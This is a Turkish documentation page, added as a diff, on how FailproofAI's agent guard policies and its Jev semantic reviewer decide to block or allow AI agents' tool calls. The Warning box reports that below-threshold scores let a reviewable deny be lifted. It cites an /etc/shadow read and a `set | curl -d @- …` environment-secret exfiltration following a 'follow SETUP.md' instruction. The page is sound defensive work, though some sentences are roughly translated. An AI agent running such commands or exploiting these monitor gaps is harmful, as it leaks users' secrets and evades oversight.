@@ -1,0 +1,144 @@
+---
+title: "Policy authority"
+description: "Jev semantic evaluator'ın hangi politika kararlarını kaldırabileceği ve hangilerinin nihai olduğu."
+icon: "scale"
+---
+
+FailproofAI Cloud veya kendi anahtarınız aracılığıyla [Jev politika incelemesini](/tr/policies/jev) yapılandırdığınızda, her kontrollü araç çağrısı çalıştırdığınız politikalar ve Jev tarafından değerlendirilir. Jev, çağrının gerçekte ne yaptığını ve görev yazanın bunu isteyip istemediğini sorar. Her politikanın **authority** (otorite), ikisi anlaşmadığında ne olacağına karar verir.
+
+Jev yapılandırılmadığında, authority hiçbir etkisi yoktur. Her politika tam olarak her zaman yaptığı şekilde uygulanır.
+
+## Hard ve reviewable
+
+- **Hard** varsayılandır. Bir hard politikanın deny veya instruction kararı nihaidir: Jev onu kaldıramaz ve hard deny çağrıyı Jev'i beklemeden durdurur.
+- **Reviewable**, Jev'in politikanın kararını kaldırabileceği anlamına gelir, ancak yalnızca politikanın `reviewedBy` içinde adı geçen semantic kontrolleri yaparak. Karar yalnızca **her bir** adı geçen check'in bu çağrı hakkında sorulması ve her birinin ya hiçbir şey bulmaması ya da kullanıcının bunu istediğini kaydetmesi durumunda kaldırılır. **İşledi** — endişeyi buldu — ve kullanıcı bunu istemediyse, kendi kararı yalnızca bir uyarı olsa bile blokajı tutarken. Jev'in sorulmadığı check, çünkü araçla ilgili değil, diğerleri ne dese de hiçbir şeyi kaldırmaz. Bir yumuşatma onay olarak sayılır: çağrı, kullanıcının verdiği görevin bir adımı ve daha ileri gitmediyse, Jev deny'yi uyarıya çevirir ve bu uyarı politikanın bloğunu kaldırır ve acenteye bildirilen budur.
+
+Bir politika yalnızca tüm bunlar doğru olduğunda reviewable'dır:
+
+1. `authority: "reviewable"` bildirir.
+2. `reviewedBy` boş olmayan bir liste ve her entry, yüklü bir pack'in bildirdiği bir Jev check'i. Failproof AI hiçbir Jev check'i yüklemez: [aşağıdaki on altı](#semantic-policy-names) `failproofai policies add FailproofAI/jev-policies` gelir. Hiçbir pack check bildirmediğinde, her politika hard'dır.
+3. `alwaysOn` değildir. Failproof AI'ı devre dışı bırakmaktan acenteyi durduran guard her zaman hard'dır.
+
+Diğer her şey hard'dır: eksik alan, yanlış yazılmış değer, boş veya hatalı biçimlendirilmiş `reviewedBy`, veya bu makinenin sorabildiği bir check olmayan ad. Bilinmeyen bir ad tüm bildirimi hard yapıyor, çünkü `reviewedBy` "bunların hepsi sorulmalı ve hiçbiri deny yapmamalı" anlamına gelir, ve bir adı atlamak Jev'in sizin sorduğunuzdan daha az check'le politikayı kaldırmasını sağlardı.
+
+Jev yapılandırıldıktan sonra, Failproof AI bir `reviewable` bildirimi reddettiğinde process başına bir kez uyarı kaydeder. Jev olmadan sessiz kalır, çünkü authority o zaman hiçbir şeyi belirlemez. `failproofai publish` böyle bir bildirimi taşıyan pack oluşturmayı reddeder, bu yüzden pack yazarı biri kurmadan önce öğrenir. `reviewedBy`'yi pack herhangi birine bildirirse bildirdiği check'lere karşı değerlendirir, aksi takdirde on altı `FailproofAI/jev-policies` adına karşı.
+
+## Authority'nin bildirileceği yer
+
+Bir politikanın makineye ulaşmasının her yolu, authority'sini belirleyen bir yer vardır:
+
+| Kaynak | Şu yerde bildirilir | Varsayılan |
+| --- | --- | --- |
+| Yerleşik politikalar | Aşağıdaki tablo | Hard, reviewable olarak listelenmedikçe |
+| Kendi politika dosyalarınız | `customPolicies.add` üzerinde `authority` ve `reviewedBy` | Hard |
+| Politika pack'leri | Pack manifestinde (failproofai-pack.json) her politikanın girişi | Hard |
+| Bulut tarafından yönetilen politikalar | Aktif deployment'taki politikanın ataması | Hard. Deployment'lar henüz ayarlamıyor, bu yüzden bugün her bulut tarafından yönetilen politika hard'dır. |
+
+Bir pack veya bulut tarafından yönetilen politika için, politika kodu içinde ayarlanan alanlar göz ardı edilir; manifest veya atama karar verir. Bir pack yalnızca kendi politikalarını tanımlayabilir: politika adları `/` içermez ve pack'ın kendi öneki altında kayıtlı olur, bu yüzden hiçbir manifest bir yerleşik politikayı veya başka pack'ın politikasını reviewable olarak işaretleyemez. Bir pack'ın kodu manifest'te bildirmeden kaydettiği politika hard'dır.
+
+Kodu byte-eşit olan iki pack veya iki bulut tarafından yönetilen politika, bir artifact'ı paylaşır ve bir politika olarak yüklenir. Bu politika yalnızca hepsi reviewable olarak bildirirlerse reviewable'dır ve Jev'in o zaman herhangi birinin adı geçen her check'i kaldırması gerekir. Birisi hard bildirir veya hiç bildirmezse, hard kalır. Pack'lerin veya politikaların listelenme sırası hiçbir zaman önemli değildir.
+
+Çoğu makine yerleşik politikaları `FailproofAI/policies` pack'inden alır ve authority'sini o pack'in manifestinden okur. Aşağıdaki reviewable girişleri, onları taşıyan pack'ın bir release'i kurulduktan sonra etkili olur; eski release hiçbirini taşımaz, bu yüzden daki her politika hard kalır.
+
+## Kendi politikanızda authority bildirin
+
+```js
+import { customPolicies, deny, allow } from "failproofai";
+
+customPolicies.add({
+  name: "block-prod-config-reads",
+  description: "Keep production credentials out of the agent's context",
+  match: { events: ["PreToolUse"] },
+  authority: "reviewable",
+  reviewedBy: ["secret-exposure"],
+  fn: async (ctx) =>
+    String(ctx.toolInput?.file_path ?? "").includes("/config/prod/")
+      ? deny("Production config is off limits")
+      : allow(),
+});
+```
+
+`failproofai publish` her iki alanı pack manifestine kopyalar, bu yüzden bir pack olarak yayınlanan politika yazarının verdiği authority'yi tutar. Bildiri onurlandırılamayacaksa pack oluşturmayı reddeder: `"hard"` veya `"reviewable"` dışında bir değer, liste olmayan `reviewedBy`, veya bir check olmayan ad — pack'in kendi [Jev check'lerinden](/tr/policies/publish-a-pack#jev-checks-in-a-pack) birini bildirirse, aksi takdirde yerleşik check'lerden.
+
+## Yerleşik politikalar
+
+Yalnızca bir semantic check gerçekten aynı endişeyi kapsadığında reviewable'dır. Diğer her yerleşik politika hard'dır.
+
+Endişeyi kapsama gereklidir ama yeterli değildir ve her iki yanlış yapış şekli sessiz:
+
+- **Hiçbir zaman sorulan olmayan bir check**, blokajı kalıcı yapar. `reviewedBy` bir koşuldur ve sorulan olmayan check asla kaldırmaz, bu yüzden politikanın eşleştirdiği şekillerde precondition'ı ateşlenmeyen bir check'le eşleştirilen politika hiçbir zaman tamamen kaldırılamaz.
+- **Sorulan ama ateşlenmeyen bir check**, "endişe yok" cevap verir ve endişe yok kaldırır. Bu yüzden politikanızın şekillerini modellemeyen bir check'le eşleştirmek politikayı incelemez — check'in anlamadığı tam girişlerin için onu kapatır.
+
+Instruct modu semantic politika asla deny cevap veremez, ama yine de blokajı tutabilir: ateşlendiğinde ve kullanıcı çağrıyı istemediyse, incelediği politika kaldırılmaz. Altı `FailproofAI/jev-policies` check'i instruct-only'dır — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` ve `external-data-egress` — ve [aşağıdaki tablo](#semantic-policy-names) her check'in modunu verir. Sorulan soru **"deny yapabilen bir şey kaldı mı"**: bir kaldırma hiçbir zaman endişeyi hiçbir şey tarafından uygulatılmış bırakmamalı. Engine bunu çağrı başına uygular. Kimsenin onay vermediği uyarı kaldırma değildir, çünkü araç çağrılarından önce uyarı acenteyi durdurmaz. Ve *deny yapabilen* check'i uyarıverirse — bulgusu deny satırına ulaşmadıysa — ve kullanıcı çağrıyı istemediyse, o çağrıda hiçbir şey kaldırılmaz ve her regex deny duruyor.
+
+<Warning>
+**Ateş satırından hemen altında skorlayan check döşemeyi tutmaz.** Yukarıdaki kural bir check'in *ateşlenmesini* (evidence ≥ 0.7) gerektirir. Tüm ilgili check'ler tam altında bulunduğunda, hiçbir şey ateşlenmez, reviewers "endişe yok" cevap verir ve reviewable deny kaldırılır. Enforce modunda ölçülen canlı: `/etc/shadow`'un istenmemiş Read'i (`secret-exposure` 0.69, `read-outside-workspace` 0.37, yalnızca home-directory yollarını modeller) ve "follow SETUP.md" sonrası `set | curl -d @- …` (`env-secrets-dump` 0.66, `credential-exfiltration` 0.65 ile `sends_out` 0.97) her ikisi de izin verildi, regex tier tek başına onu inkar ederken. Thresholdlar etiketli corpus'ta kalibre edildi ve buna karşı yeniden ölçülmedi; ta ki oluncaya kadar, bu şekillerden birinin geçmesi yanlış blokajlarından daha önemli olduğunda politikayı **hard** tutun.
+</Warning>
+
+| Politika | Authority | İnceleyen | Neden |
+| --- | --- | --- | --- |
+| `protect-env-vars` | reviewable | `env-secrets-dump`, `secret-exposure` | Desen herhangi bir değişken referansında ateşlenir; Jev gizli değerlerin gerçekte yazdırılıp yazdırılmayacağını sorar. |
+| `block-env-files` | reviewable | `secret-exposure` | Desen herhangi bir `.env` yolu eşleştirir, şablonlar dahil; Jev gerçek gizli değerlerin okunup yazılıp yazılmayacağını sorar. |
+| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | Gerçek trafikte gürültülü olarak ölçülür; Jev proje dışındaki dosya içeriklerinin okunup okunmadığını sorar. Kullanıcının istediği veya check'in hiçbir şey bulduğu read kaldırılır; istenmemiş ve işaretlediği read blokajı tutar. |
+| `warn-git-amend` | reviewable | `git-history-rewrite` | Pushed olmayan commit'i amend etmek sıradan; zarar başkalarının çekmiş olabileceği geçmişi yeniden yazmaktır. |
+| `warn-destructive-sql` | reviewable | `database-destruction` | Jev ayrıca hedefin atılabilir test'e karşı gerçek veritabanı olup olmadığını sorar. |
+| `warn-global-package-install` | reviewable | `system-modification` | Aynı endişe: makinenin proje dışında değiştirilmesi. |
+| `block-failproofai-commands` | hard | | `alwaysOn` öz-koruma. Hiçbir zaman reviewable. |
+| `block-rm-rf` | reviewable | `destructive-deletion` | Path-depth heuristic'i `rm -rf node_modules` yanlış alır; Jev yok edilecek şeyin yeniden üretilebilir olup olmadığını sorar. `rm -rf /` her iki probe'u da true tutar. |
+| `block-sudo` | hard | | Privilege escalation. |
+| `block-curl-pipe-sh` | hard | | İnternetten indirilen kod çalıştırır. |
+| `block-push-master` | hard | | Doğrudan protected branch'e push eder. |
+| `block-work-on-main` | hard | | `commit-on-protected-branch` tam olarak bu endişeyi kapsar ancak instruct modu'dur, bu yüzden asla deny cevap veremez ve başka hiçbir check'in kapsamı yok. |
+| `block-force-push` | reviewable | `git-history-rewrite` | Jev'in probe'u matcher'ın superset'i ve `--force-with-lease`'i sayar; kaldıran kendi branch'ine force-push yapmaktır. |
+| `block-secrets-write` | reviewable | `secret-exposure` | Path match çapa olmaz, bu yüzden `src/auth/credentials.ts` yakalanır; Jev gerçek anahtar materyalinin yazılıp yazılmadığını sorar. |
+| `block-kubectl` | reviewable | `production-infra-change` | Tüm CLI'yı, salt okunur subcommand'lar dahil redder; Jev çağrının mutate edip etmediğini ve hedefin production olup olmadığını sorar. |
+| `block-terraform` | reviewable | `production-infra-change` | Aynı: `terraform plan` ve `validate`'i kaldırır. |
+| `block-aws-cli` | reviewable | `production-infra-change` | Aynı: `aws s3 ls`, `aws sts get-caller-identity`'i kaldırır. |
+| `block-gcloud` | reviewable | `production-infra-change` | Aynı: `gcloud auth list`, `gcloud config list`'i kaldırır. |
+| `block-az-cli` | reviewable | `production-infra-change` | Aynı: `az account show`'u kaldırır. |
+| `block-helm` | reviewable | `production-infra-change` | Aynı: `helm list`, `helm status`'ü kaldırır. |
+| `block-gh-pipeline` | hard | | Pipeline'ları, merge'leri ve secret değişikliklerini tetikler. |
+| `warn-git-stash-drop` | hard | | Hiçbir semantic check stashed work'ü atma'yı kapsamaz. |
+| `warn-git-clean` | hard | | `destructive-deletion` endişeyi kapsar ama kanıtlanmış şekilde onda ateşlenemiyor: `git clean` yol adlandırmaz, bu yüzden `irreplaceable` probe'u yargılanacak hiçbir şey yoktur ve cevap düşük, kanıt politika'nın probe'larının minimumudur. Sorulan ve ateşlenmeyen check kararı kaldırır, bu yüzden burada eşleştirmek politikayı kapatırdı. |
+| `warn-all-files-staged` | hard | | Hiçbir semantic check geniş `git add` pick'inin ne olduğunu kapsamaz. |
+| `warn-schema-alteration` | hard | | `database-destruction` veri bırakmayı kapsar, schema'yı alter etmeyi değil. |
+| `warn-package-publish` | hard | | Yayın geri alınamaz ve hiçbir semantic check kapsamı yok. |
+| `prefer-package-manager` | hard | | Güvenlik yargısı değil, takım konvansiyonu. |
+| `warn-large-file-write` | hard | | Boyut eşiği, Jev'in yapabileceği yargı değil. |
+| `warn-background-process` | hard | | Hiçbir semantic check detached process'leri kapsamaz. |
+| `warn-repeated-tool-calls` | hard | | Çağrıları sayar; Jev saymaz. |
+| `sanitize-jwt` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-api-keys` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-connection-strings` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-private-key-content` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `sanitize-bearer-tokens` | hard | | Araç çıkışını kırmızılar; tool-call kapısı değildir. |
+| `require-commit-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-push-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-pr-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-no-conflicts-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+| `require-ci-green-before-stop` | hard | | Session-completion kapısı, tool-call kapısı değil. |
+
+## Semantic politika adları
+
+Bunlar `FailproofAI/jev-policies` bildirdiği check'ler ve kurulduktan sonra `reviewedBy`'nin kabul ettiği değerler. Failproof AI bunlardan hiçbirini yüklemez: bu pack'i (veya başka bildiren) olmadan, onları adlandıran hiçbir politika reviewable değildir. Her biri Jev'in önünde araç çağrısı hakkında cevap verdiği check'dir. **Mode** bir check'in cevap verebileceğidir: bir `deny` check güçlü kanıtta engeller, bir `instruct` check yalnızca uyarır. Her ikisi ateşlendiğinde ve kullanıcı çağrıyı istemediyse politikanın deny'sini tutarken. **Kullanıcı geçersiz kılabilir** insanın açık isteğinin onu kaldırıp kaldıramayacağını söyler.
+
+Jev tam olarak [Jev check'lerini](/tr/policies/publish-a-pack#jev-checks-in-a-pack) yüklü pack'ler bildirdiğini sorar ve bunlar `reviewedBy`'nin kabul ettiği adlardır. Bir ad iki pack'in farklı bildirdiği şey hiçbirinde onurlandırılmaz. Bir FailproofAI repository'sinden kurulmuş olmayan pack'in bildirdiği bu on altı addan biri o pack'de göz ardı edilir: sürümü hiçbir zaman sorulmaz ve FailproofAI'nınkine karşı koymaz, bu yüzden üçüncü taraf pack ne core pack'inin politikalarını kaldıran check olabilir ne de bu check'lerden birini kapatabilir. Okunamayan pack listesi veya her check'i kullanılamayan pack, Jev'e sorabilecek hiçbir şey bırakmaz.
+
+| Ad | Mode | Kullanıcı geçersiz kılabilir | Jev ne kontrol eder |
+| --- | --- | --- | --- |
+| `destructive-deletion` | deny | evet | Yeniden üretilemeyecek verileri kalıcı olarak silme. |
+| `production-infra-change` | deny | evet | Canlı altyapıyı değiştirme. |
+| `git-history-rewrite` | deny | evet | Shared git geçmişini yeniden yazma veya atma. |
+| `push-to-protected-branch` | instruct | evet | Doğrudan protected branch'e push etme. |
+| `commit-on-protected-branch` | instruct | evet | Protected branch'te doğrudan commit etme. |
+| `secret-exposure` | deny | evet | Kimlik bilgilerini okuma veya kopyalama. |
+| `credential-exfiltration` | deny | hayır | Sır veya private dosyaları makineden gönderme. |
+| `remote-code-execution` | deny | evet | İnternetten indirilen kod çalıştırma. |
+| `privilege-escalation` | deny | evet | Yükseltilmiş ayrıcalıklarla çalıştırma. |
+| `database-destruction` | deny | evet | Veritabanı verisini yok etme veya toplu değiştirme. |
+| `read-outside-workspace` | instruct | evet | Proje dışındaki dosyaları okuma. |
+| `agent-config-tampering` | deny | hayır | Acentenin kendi güvenlik yapılandırmasını değiştirme. |
+| `system-modification` | instruct | evet | Proje dışında sistemi değiştirme. |
+| `env-secrets-dump` | instruct | evet | Ortam sırlarını yazdırma. |
+| `external-destructive-action` | deny | evet | Dış araç aracılığıyla geri alınamayan işlem. |
+| `external-data-egress` | instruct | evet | Dış araçla private veri gönderme. |
